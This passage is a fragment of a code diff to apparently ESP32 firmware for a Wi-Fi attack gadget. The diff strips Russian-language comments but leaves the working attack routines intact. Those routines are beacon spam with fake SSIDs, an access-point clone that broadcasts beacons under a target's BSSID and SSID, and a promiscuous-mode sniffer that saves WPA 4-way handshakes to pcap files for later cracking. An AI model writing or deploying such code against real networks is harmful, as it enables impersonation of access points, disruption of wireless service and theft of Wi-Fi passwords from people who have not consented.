   "FBI Surveillance Van", "Starlink", "Guest Network", "SpamBeacon", "TellMyWiFiLoveMe",
 };
 
-static void beaconSpamCore(int mode) { // 0 = случайные SSID, 1 = клон из scan-списка
+static void beaconSpamCore(int mode) {
   gfxHeader(mode ? "BEACON SPAM LIST" : "BEACON SPAM RANDOM");
   if (!wfOk) { gfxNote("wifi fail"); return; }
   int n = 0;
@@ -1125,7 +1009,6 @@ static void beaconSpamCore(int mode) { // 0 = случайные SSID, 1 = кл�
 static void wfBeaconSpamRandom() { beaconSpamCore(0); }
 static void wfBeaconSpamList()   { beaconSpamCore(1); }
 
-// AP Clone: beacon от имени выбранной точки (её BSSID/SSID/канал).
 static void wfApClone() {
   gfxHeader("AP CLONE");
   gfxNote("scan...");
@@ -1152,10 +1035,6 @@ static void wfApClone() {
   logf("[clone] '%s' sent=%ld", a.ssid, sent);
 }
 
-// ---------- 5. Сниффер EAPOL (4-way handshake) → SD ----------
-// Кадры EAPOL пишутся в /handshakes/<SSID>_<bssid>.pcap. SSID берётся из
-// кэша wfScanList() ДО включения promisc: скан внутри promisc невозможен
-// (WIFI_SCAN_FAILED) — имя цели в имени файла решается из pre-scan.
 static void IRAM_ATTR hsRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
   int len = p->rx_ctrl.sig_len;
@@ -1164,13 +1043,9 @@ static void IRAM_ATTR hsRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   uint8_t fc = f[0];
   bool isData = (fc & 0x0C) == 0x08;
   if (!isData) return;
-  const uint8_t* bssid = f + 16; // addr3 = BSSID при ToDS и FromDS. addr2 (f+10)
-                                 // на ToDS (M2/M4 от станции) = MAC станции:
-                                 // на нём handshake резался на два файла.
+  const uint8_t* bssid = f + 16;
   int hlen = ((fc & 0x80) ? 26 : 24); // +QoS
   if (len < hlen + 14 + 4) return;
-  // EtherType по RFC1042: LLC(AA AA 03)+SNAP OUI(00 00 00) = 8 байт от начала
-  // payload, EtherType на hlen+6 (24+6=30 — совпадает с Marauder payload[30]).
   if (f[hlen + 6] == 0x88 && f[hlen + 7] == 0x8E) { // ethertype EAPOL
     uint8_t w = (s_hsW + 1) % HS_Q_LEN;
     if (w != s_hsR) {
